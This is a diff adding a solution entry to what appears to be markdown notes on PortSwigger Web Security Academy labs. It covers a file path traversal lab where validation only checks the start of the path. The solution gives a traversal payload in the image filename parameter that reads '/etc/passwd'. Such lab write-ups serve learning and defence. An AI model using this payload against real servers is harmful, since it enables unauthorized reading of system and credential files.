@@ -90,3 +90,18 @@
     3. `curl` an URL that is `200` matched.
 
 </details>
+
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/file-path-traversal/lab-validate-start-of-path):<br>File path traversal, validation of start of path
+
+</summary>
+
+***This lab contains a [path traversal](https://portswigger.net/web-security/file-path-traversal) vulnerability in the display of product images.<br>The application transmits the full file path via a request parameter, and validates that the supplied path starts with the expected folder.<br>To solve the lab, retrieve the contents of the `/etc/passwd` file.***
+
+- Solution
+
+    1. Change `/image?filename=/var/www/images/37.jpg` to `/image?filename=/var/www/images/../../../etc/passwd`
+
+</details>
